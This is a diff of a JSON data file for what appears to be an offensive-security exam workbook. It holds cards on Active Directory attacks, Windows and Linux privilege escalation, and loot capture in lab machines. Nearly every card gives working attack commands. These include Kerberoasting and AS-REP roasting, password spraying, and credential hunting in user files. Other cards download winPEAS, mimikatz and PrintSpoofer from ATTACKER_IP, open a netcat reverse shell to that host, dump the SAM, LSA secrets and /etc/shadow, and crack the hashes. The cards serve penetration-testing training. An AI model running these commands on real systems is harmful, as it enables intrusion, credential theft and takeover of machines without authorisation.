+    "when": "The credential does not authenticate to this host at all - COMPLETE here; check the account on the other hosts with the spray loop.",
+    "next": "v3-ad-newcred-loop"
+   },
+   {
+    "set": "working",
+    "when": "Still working through it. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "blocked",
+    "when": "Something is missing - note what it is, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-ad-lowpriv",
+    "title": "Low-privilege user — loot what you can, then escalate",
+    "why": "local or domain user"
+   },
+   {
+    "id": "v3-sa-postwin",
+    "title": "Local admin on this host — SYSTEM, flag, dump, spray",
+    "why": "local admin"
+   },
+   {
+    "id": "v4-ad-takeover",
+    "title": "Domain admin — take the domain and every proof",
+    "why": "domain admin"
+   }
+  ],
+  "tools": [
+   "netexec"
+  ],
+  "links": [],
+  "pickerLabel": "My access on this box is",
+  "pickerAll": "show every level",
+  "shells": [
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   },
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell / psexec"
+   }
+  ],
+  "forRole": "ad"
+ },
+ {
+  "id": "v4-ad-lowpriv",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "priority": 3,
+  "kind": "check",
+  "env": "either",
+  "workflow": true,
+  "title": "Low-privilege user — loot what you can, then escalate",
+  "description": "A plain user, local or domain. Two halves: what a user can read on this box right now, and - for a DOMAIN user - what the account reaches across the domain before you spend time escalating here. A domain user's value is usually in the domain, not on this box.",
+  "objective": "Take everything a user can take from this host and, if the account is a domain account, from the domain, then escalate on this host with the leads that produced.",
+  "commands": [
+   {
+    "cmd": "cmd /c \"type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig\"",
+    "explanation": "Step one: local.txt scores now, as a user. Screenshot with whoami, hostname and the IP in one frame. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
+   },
+   {
+    "cmd": "cmd /c \"cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData\"",
+    "explanation": "Step two: what a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
+   },
+   {
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "explanation": "Step three, DOMAIN user only: Kerberoast every service account. Runs from Kali, needs nothing on the box. Crack with hashcat -m 13100"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "explanation": "Step four, DOMAIN user only: collect as this user, Mark as Owned, Shortest Path from Owned Principals. The path to DA often starts at a plain user"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "DOMAIN user: a user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares -M spider_plus",
+    "explanation": "DOMAIN user: SYSVOL, NETLOGON and every share the account can read, indexed. Scripts and GPP files there hold passwords"
+   },
+   {
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
+    "explanation": "DOMAIN user: AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200"
+   },
+   {
+    "cmd": "whoami /priv",
+    "explanation": "SeImpersonatePrivilege (service accounts, IIS, MSSQL): PrintSpoofer or GodPotato gives SYSTEM in one command - go to Windows Privilege Escalation now",
+    "env": "windows"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"iwr http://<KALI_IP>/winPEASx64.exe -o C:\\\\Users\\\\Public\\\\wp.exe; C:\\\\Users\\\\Public\\\\wp.exe quiet\"",
+    "explanation": "Then escalate here: winPEAS as the user, read it against the Windows Privilege Escalation tab. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths",
+    "env": "windows"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "A proper shell for a user in Remote Management Users, with upload and download built in - better than a reverse shell for the loot steps above"
+   }
+  ],
+  "expected": "local.txt prints as the user. cmdkey lists stored targets or says none. GetUserSPNs prints one $krb5tgs$ line per service account, or 'No entries found'. bloodhound-python writes a zip of JSON files. The spray prints [+] per host the account is valid on, (Pwn3d!) where it is admin.",
+  "interpretation": "Order matters by what the account IS. A LOCAL user has one host: flag, read what you can, then privesc on that host - nothing else exists for it. A DOMAIN user has the whole set: before escalating here, Kerberoast, roast, spray and collect, because the fastest route to admin on this box is often a different account that is already admin, and the fastest route to the DC is often not through this box at all. Then come back and escalate here with winPEAS and the privesc tab, and when you are admin, the local admin card takes over.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A Kerberoast hash cracked, a stored credential found, or the spray hit another host - record it in Evidence and run the new-credential loop.",
+    "next": "v3-ad-newcred-loop"
+   },
+   {
+    "set": "done_find",
+    "when": "Nothing new from the user half, but a privesc lead (SeImpersonate, a service, a task) - record it and go to Windows Privilege Escalation.",
+    "next": "v3-wpe-0"
+   },
+   {
+    "set": "done_none",
+    "when": "local.txt taken, nothing readable, no roastable accounts, no spray hits and no privesc lead - COMPLETE; this box waits for a credential from elsewhere."
+   },
+   {
+    "set": "working",
+    "when": "Still working through it. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "blocked",
+    "when": "Something is missing - note what it is, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-ad-state",
+    "title": "Which state am I in?",
+    "why": "back to the gauge"
+   },
+   {
+    "id": "v3-sa-postwin",
+    "title": "Local admin on this host",
+    "why": "once you are admin here"
+   },
+   {
+    "id": "v3-ad-3",
+    "title": "Kerberoasting",
+    "why": "the full Kerberoast card"
+   }
+  ],
+  "tools": [
+   "impacket-GetUserSPNs",
+   "bloodhound-python",
+   "netexec",
+   "evil-winrm"
+  ],
+  "links": [],
+  "forRole": "ad"
+ },
+ {
   "id": "v3-wpe-0",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Windows situational awareness",
@@ -15034,7 +15857,7 @@
    {
     "see": "A port in netstat -ano bound to 127.0.0.1 only (3306, 8080, 5985, 1433, custom)",
     "then": "Forward it to Kali and work it as a new service - it was hidden from the scan",
-    "next": "v3-wpe-12"
+    "next": "v3-sa-42d"
    },
    {
     "see": "Backup Operators, Server Operators, DnsAdmins, Print Operators, Hyper-V Admins in whoami /groups",
@@ -16708,7 +17531,7 @@
    {
     "set": "done_none",
     "when": "Autorun entries exist but none point at a binary you can write - no autorun vector here. COMPLETE.",
-    "next": "v3-wpe-12"
+    "next": "v3-sa-42d"
    },
    {
     "set": "review",
@@ -16735,329 +17558,8 @@
   "seeAlso": null
  },
  {
-  "id": "v3-wpe-12",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "Internal services on localhost",
-  "description": "Services bound to 127.0.0.1 are invisible from outside but often have weaker security. Use port forwarding to access them from your attacker machine.",
-  "commands": [
-   {
-    "cmd": "netstat -ano | findstr \"LISTENING\" | findstr \"127.0.0.1\"",
-    "explanation": "Find services listening only on localhost - your hidden attack surface"
-   },
-   {
-    "cmd": "netstat -ano | findstr \":8080 :8443 :3000 :5000 :9090\"",
-    "explanation": "Check for common internal web/app ports - admin panels, APIs, debug interfaces"
-   },
-   {
-    "cmd": "curl http://127.0.0.1:8080/ -v",
-    "explanation": "From the target, probe an internal service directly before building a tunnel"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "chisel",
-    "url": "https://github.com/jpillora/chisel"
-   },
-   {
-    "label": "socat",
-    "url": "http://www.dest-unreach.org/socat/"
-   },
-   {
-    "label": "Ligolo-ng",
-    "url": "https://github.com/nicocha30/ligolo-ng"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find services bound to 127.0.0.1 on this host and reach them from Kali, since internal services are often weaker.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "A chisel server on Kali and the chisel binary on the target, or SSH access for a local forward"
-   }
-  ],
-  "expected": "netstat lists 127.0.0.1:PORT lines you cannot reach from Kali. A direct curl on the target shows whether the service responds and what it is. After forwarding, the port is reachable from your Kali box and you enumerate it like any other service.",
-  "interpretation": "A 127.0.0.1-only listener is the finding; a service on 0.0.0.0 is already reachable and needs no tunnel. Probe it on the target first (curl) so you know what you are forwarding before spending time on a tunnel - a localhost admin panel or API is worth it, an internal health check is not. The chisel reverse forward depends on the Kali server being up and outbound access to ATTACKER_IP; a forward that never appears usually means the server is down, egress is filtered, or AV caught chisel, not that the service vanished. SSH -L is the clean alternative when SSH is available. This overlaps the port-forwarding card - use whichever is open, and remember internal does not mean exploitable until you actually enumerate it.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A localhost-only service identified and forwarded out - enumerate it from Kali as a new target. Record it in Evidence, then: Windows Exploit Suggester & kernel exploits."
-   },
-   {
-    "set": "done_none",
-    "when": "netstat shows nothing bound only to localhost worth attacking - no hidden surface. COMPLETE."
-   },
-   {
-    "set": "review",
-    "when": "A localhost service exists but the tunnel will not come up - check the Kali server, egress and AV."
-   },
-   {
-    "set": "blocked",
-    "when": "No tunneling tool works and SSH is unavailable - find another forwarding method. Note what is missing, and come back when you have it."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "chisel.exe client ATTACKER_IP:8000 R:8080:127.0.0.1:8080",
-    "explanation": "Chisel reverse forward of the internal port back to Kali",
-    "note": "Needs the chisel server running on Kali and the client reaching ATTACKER_IP."
-   },
-   {
-    "cmd": "ssh -L 8080:127.0.0.1:8080 user@$IP",
-    "explanation": "SSH local forward when SSH access is available - no tool transfer needed"
-   }
-  ],
-  "conditional": {
-   "when": "netstat shows a service listening only on 127.0.0.1 that is worth attacking and not reachable from outside"
-  },
-  "install": "chisel is not on this Kali: download the Linux and Windows release binaries from https://github.com/jpillora/chisel before the exam. ligolo-ng IS installed (ligolo-proxy / ligolo-agent) and is what PEN-200 teaches - the pivoting reference card has the full recipe.",
-  "seeAlso": [
-   {
-    "id": "v3-pivot-0",
-    "why": "ligolo-ng, the installed pivot tool, step by step"
-   }
-  ]
- },
- {
-  "id": "v8-sa-state-win",
-  "phase": "Standalone: Loot & State (Windows)",
-  "env": "windows",
-  "kind": "check",
-  "priority": 0,
-  "title": "Which state am I in? - pick your access, get the commands for it",
-  "objective": "Decide from one command whether this shell is a low-privilege user or Administrator/SYSTEM, and go straight to the loot steps for that state.",
-  "description": "Pick the access you have and the card shows only what to run at that level. Not sure? Pick that first.",
-  "commands": [
-   {
-    "cmd": "whoami /all",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "Mandatory Label: Medium = user (or admin held back by UAC), High = elevated admin, System = SYSTEM"
-   },
-   {
-    "cmd": "whoami /priv | findstr /i \"SeImpersonate SeBackup SeDebug SeAssignPrimary\"",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "A user with any of these is one card from SYSTEM - note it"
-   },
-   {
-    "cmd": "net localgroup administrators",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "Your account listed here but Medium in whoami = admin under UAC: pick Admin"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
-    "shell": "ps"
-   },
-   {
-    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
-    "shell": "ps"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\wp.exe && C:\\Windows\\Temp\\wp.exe quiet",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read it with the winPEAS reading card",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe; C:\\Windows\\Temp\\wp.exe quiet",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read it with the winPEAS reading card",
-    "shell": "ps"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe; iwr http://ATTACKER_IP/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe; C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card",
-    "shell": "ps"
-   },
-   {
-    "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
-    "section": "SHELL",
-    "route": "Admin",
-    "explanation": "[KALI] With the admin's password: a SYSTEM shell over SMB, no UAC in the way"
-   },
-   {
-    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
-    "section": "SHELL",
-    "route": "Admin",
-    "fallback": true,
-    "useWhen": "psexec is blocked - log in and right-click 'Run as administrator'",
-    "explanation": "[KALI] An RDP desktop gives you an elevated cmd with ~/evil mounted as \\\\tsclient\\evil"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Admin",
-    "explanation": "proof.txt from the elevated shell, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Admin",
-    "explanation": "proof.txt from the elevated shell, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
-    "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP",
-    "section": "DUMP",
-    "route": "Admin",
-    "explanation": "[KALI] SAM and LSA secrets in one go. Every hash goes into Loot"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "ps"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Logged-on users' hashes and cleartext, the SAM and LSA secrets"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives, pull them with evil-winrm: download C:/Windows/Temp/sam (same for sys, sec), then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "ps"
-   },
-   {
-    "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' --local-auth --continue-on-success",
-    "section": "SPRAY",
-    "route": "SYSTEM",
-    "explanation": "[KALI] Reused local Administrator hashes are the cheapest next box"
-   }
-  ],
-  "expected": "whoami /all ends with a Mandatory Label line: Medium Mandatory Level = user, High = elevated admin, System = SYSTEM.",
-  "interpretation": "Read the label line, not the group list: an admin at Medium integrity cannot write to Program Files or read SAM until it elevates. Decide the state, click the row below, and the next card is the right one for it.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "State known and the matching card opened. Record it in Evidence, then: the proof card for this state.",
-    "next": "v8-sa-proof-win"
-   },
-   {
-    "set": "review",
-    "when": "Admin group but Medium integrity - UAC. Come back after a foothold, a credential or a tunnel, or after a UAC bypass / RDP login."
-   },
-   {
-    "set": "done_none",
-    "when": "Commands run, state read. COMPLETE."
-   },
-   {
-    "set": "blocked",
-    "when": "No shell on this box yet - come back when you have one. Note what is missing, and come back when you have it."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-wpe-0",
-    "label": "Windows situational awareness - the full read"
-   }
-  ],
-  "workflow": true,
-  "pickerLabel": "My access on this box is",
-  "pickerAll": "show every level",
-  "shells": [
-   {
-    "id": "cmd",
-    "label": "cmd · RDP / rev shell / psexec"
-   },
-   {
-    "id": "ps",
-    "label": "PowerShell · evil-winrm"
-   }
-  ]
- },
- {
   "id": "v8-sa-proof-win",
-  "phase": "Standalone: Loot & State (Windows)",
+  "phase": "Standalone: Loot & Proof (Windows)",
   "title": "Capture proof flags - local.txt and proof.txt, one screenshot each",
   "description": "local.txt is the low-priv proof, proof.txt the admin/root proof. Capture each with the flag, whoami, hostname and the IP in ONE screenshot - no screenshot, no points. Tick the box in the Workbook (User / Root) the moment you have it; the score bar counts those.",
   "commands": [
@@ -17194,7 +17696,7 @@
  },
  {
   "id": "v3-sa-postwin-standalone",
-  "phase": "Standalone: Loot & State (Windows)",
+  "phase": "Standalone: Loot & Proof (Windows)",
   "title": "Windows post-exploit — the order to do it in",
   "description": "After getting admin/SYSTEM on a standalone Windows box: dump local SAM, check for stored creds, and check if the box is domain-joined. If it is — switch to AD Set workflow.",
   "commands": [
@@ -17228,7 +17730,7 @@
   "guides": [
    {
     "title": "Standalone vs domain-joined",
-    "text": "systeminfo shows WORKGROUP → standalone. A real domain name → domain-joined. If domain-joined: any creds you dump may be domain creds. Switch to AD Set: 3 Loot & State for the full domain workflow."
+    "text": "systeminfo shows WORKGROUP → standalone. A real domain name → domain-joined. If domain-joined: any creds you dump may be domain creds. Switch to AD Set: 3 Loot & Proof for the full domain workflow."
    },
    {
     "title": "Every cred gets sprayed",
@@ -17324,7 +17826,7 @@
  },
  {
   "id": "v3-wpe-9",
-  "phase": "Standalone: Loot & State (Windows)",
+  "phase": "Standalone: Loot & Proof (Windows)",
   "title": "SAM/SYSTEM dump methods (multiple techniques)",
   "description": "Multiple ways to get local account hashes. Always try reg save first (simplest). Volume Shadow Copy if reg save fails. These hashes enable pass-the-hash to other machines.",
   "commands": [
@@ -17415,114 +17917,8 @@
   "seeAlso": null
  },
  {
-  "id": "v8-sa-state-lin",
-  "phase": "Standalone: Loot & State (Linux)",
-  "env": "linux",
-  "kind": "check",
-  "priority": 0,
-  "title": "Which state am I in? - pick your access, get the commands for it",
-  "objective": "Decide from one command whether this shell is a low-privilege user or root, and go straight to the loot steps for that state.",
-  "description": "Pick the access you have and the card shows only what to run at that level. Not sure? Pick that first.",
-  "commands": [
-   {
-    "cmd": "id && sudo -n true 2>&1 | head -1",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "uid=0 = root. Anything else is a user; the sudo line says whether passwordless sudo exists"
-   },
-   {
-    "cmd": "sudo -l 2>/dev/null; groups",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "A sudo rule, or docker / lxd / disk in groups, means root is one card away"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "cat ~/local.txt /home/*/local.txt 2>/dev/null; id; hostname; ip -4 a | grep inet",
-    "section": "FLAG",
-    "route": "User",
-    "explanation": "local.txt in one screenshot with id, host and IP - before you escalate"
-   },
-   {
-    "cmd": "cat ~/.bash_history 2>/dev/null; grep -rniE 'pass(word)?=|passwd' /var/www /opt /home 2>/dev/null | head -40",
-    "section": "LOOT",
-    "route": "User",
-    "explanation": "History and config files - database and app passwords are often reused for root or other users"
-   },
-   {
-    "cmd": "wget http://ATTACKER_IP/linpeas.sh -O /tmp/lp.sh && sh /tmp/lp.sh | tee /tmp/linpeas-output.txt",
-    "section": "ESCALATE",
-    "route": "User",
-    "explanation": "Serve ~/evil first. Send the capture back and read it with peasread"
-   },
-   {
-    "cmd": "sudo -l",
-    "section": "ESCALATE",
-    "route": "User",
-    "fallback": true,
-    "useWhen": "a sudo rule is listed",
-    "explanation": "Look the binary up on GTFOBins - usually root in one line. Full list on the Sudo permissions card"
-   },
-   {
-    "cmd": "cat /root/proof.txt; id; hostname; ip -4 a | grep inet",
-    "section": "FLAG",
-    "route": "Root",
-    "explanation": "proof.txt, one screenshot with id, host and IP"
-   },
-   {
-    "cmd": "cat /etc/shadow; ls -la /root/.ssh /home/*/.ssh 2>/dev/null",
-    "section": "LOOT",
-    "route": "Root",
-    "explanation": "Hashes and SSH keys. Copy every private key to Kali"
-   },
-   {
-    "cmd": "unshadow passwd shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rockyou.txt",
-    "section": "LOOT",
-    "route": "Root",
-    "explanation": "[KALI] After copying passwd and shadow over - cracked passwords go into Loot"
-   },
-   {
-    "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
-    "section": "SPRAY",
-    "route": "Root",
-    "explanation": "[KALI] Every password you found, across the other boxes"
-   }
-  ],
-  "expected": "id prints uid=0(root) for the root state, or a normal uid plus groups for the user state. sudo -n true prints nothing (passwordless sudo exists) or 'a password is required'.",
-  "interpretation": "uid decides the state; sudo -l and groups decide how far the user state is from root. Decide, click the row below, and the next card is the right one.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "State known and the matching card opened. Record it in Evidence, then: the proof card for this state.",
-    "next": "v8-sa-proof-lin"
-   },
-   {
-    "set": "review",
-    "when": "id says user but sudo -l shows a NOPASSWD rule - you are one command from root. Come back after a foothold, a credential or a tunnel, or run the rule now."
-   },
-   {
-    "set": "done_none",
-    "when": "Commands run, state read. COMPLETE."
-   },
-   {
-    "set": "blocked",
-    "when": "No shell on this box yet - come back when you have one. Note what is missing, and come back when you have it."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-lpe-0",
-    "label": "Linux situational awareness - the full read"
-   }
-  ],
-  "workflow": true,
-  "pickerLabel": "My access on this box is",
-  "pickerAll": "show every level"
- },
- {
   "id": "v8-sa-proof-lin",
-  "phase": "Standalone: Loot & State (Linux)",
+  "phase": "Standalone: Loot & Proof (Linux)",
   "title": "Capture proof flags - local.txt and proof.txt, one screenshot each",
   "description": "local.txt is the low-priv proof, proof.txt the admin/root proof. Capture each with the flag, whoami, hostname and the IP in ONE screenshot - no screenshot, no points. Tick the box in the Workbook (User / Root) the moment you have it; the score bar counts those.",
   "commands": [
@@ -17623,95 +18019,8 @@
   "workflow": true
  },
  {
-  "id": "v8-postlinux-user",
-  "phase": "Standalone: Loot & State (Linux)",
-  "title": "Linux post-exploit as a low-priv user — flag, loot, reuse",
-  "env": "linux",
-  "kind": "check",
-  "workflow": true,
-  "description": "Before or while you hunt for root: take the user flag, then everything this account can read. On these boxes the password that gets you root or the next box is usually in a file a normal user can open.",
-  "objective": "Bank local.txt and collect every credential, key and host name readable as this user, then try them on su, sudo and the other boxes.",
-  "commands": [
-   {
-    "cmd": "cat ~/local.txt /home/*/local.txt 2>/dev/null; id; hostname; ip a",
-    "explanation": "Step one: the user flag with id, hostname and the IP in one frame, for the screenshot. local.txt is usually in the user's home"
-   },
-   {
-    "cmd": "cat ~/.bash_history ~/.zsh_history ~/.mysql_history ~/.psql_history ~/.viminfo 2>/dev/null | grep -iE 'pass|ssh|mysql|su |sudo|curl|-p'",
-    "explanation": "History files for this user: passwords typed on the command line, hosts they connected to, files they edited"
-   },
-   {
-    "cmd": "ls -la /home/* /var/mail /var/spool/mail /opt /srv 2>/dev/null; cat /var/mail/* 2>/dev/null | head -50",
-    "explanation": "Other users' homes you can read, mail spools and the app folders. Mail to a user often carries a password or names a cron job"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "grep -rniE \"(db_)?pass(word)?['\\\"]?\\s*[:=]\" /var/www /opt /srv /home 2>/dev/null | grep -v 'Binary' | head -30",
-    "explanation": "Application config files: DB_PASSWORD, $password = and password: lines in the web root, /opt and home directories. The web app's database password is the single most reused secret on Linux boxes"
-   },
-   {
-    "cmd": "mysql -u '<USER>' -p'<PASS>' -h 127.0.0.1 --skip-ssl -e 'show databases; select user,password from mysql.user' 2>/dev/null",
-    "explanation": "Use the database credential from the config: list the databases, then dump the application's users table. Hashes there crack offline and the users are your spray list"
-   },
-   {
-    "cmd": "find / \\( -name 'id_rsa*' -o -name 'id_ed25519*' -o -name '*.kdbx' -o -name '.git-credentials' -o -name '.pgpass' -o -name '.my.cnf' -o -name '*.bak' \\) -readable 2>/dev/null | grep -v '^/proc'",
-    "explanation": "Readable keys, KeePass vaults, git, Postgres and MySQL client credential files, and backups. A readable private key is a login as its owner"
-   },
-   {
-    "cmd": "find / -type d -name .git -readable 2>/dev/null | grep -v '^/proc'",
-    "explanation": "Git repositories on the box. git log -p inside one shows every password a developer ever committed and then deleted"
-   },
-   {
-    "cmd": "su - '<USER>'",
-    "explanation": "Every password you found against every local user, including root. Lists of users with a shell: grep sh$ /etc/passwd"
-   },
-   {
-    "cmd": "sudo -l",
-    "explanation": "With the user's own password now known (from a config, history or reuse), sudo -l often shows rules it hid before. Any entry goes to the GTFOBins card"
-   },
-   {
-    "cmd": "nxc ssh $ALL_IPS -u users.txt -p passwords.txt --continue-on-success",
-    "explanation": "Every user and password you have, against SSH on every standalone box. Build the two lists on the Loot page. Then go to Linux Privilege Escalation with whatever this turned up"
-   }
-  ],
-  "expected": "local.txt prints a 32-character hash. The history and config greps print lines with passwords or connection strings, or nothing. find prints paths of readable key and credential files.",
-  "interpretation": "Work this before the privesc checklist, not after: a password in a web config or history file is the most common way from a low user to root on these boxes, through su, sudo -l or reuse. Every username in /etc/passwd with a shell is a spray target, and every password found goes on the Loot page so it is tried everywhere. The same three questions apply: a credential here is the cheapest route, a misconfiguration (a readable key, a writable file) the next, a kernel exploit the last.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A credential, key or readable secret found - record it in Evidence and Loot, try it with su and sudo -l, then spray it across the other boxes."
-   },
-   {
-    "set": "done_none",
-    "when": "Flag banked and nothing readable holds a secret - move to the Linux Privilege Escalation tab and run the checklist.",
-    "next": "v3-lpe-0"
-   },
-   {
-    "set": "review",
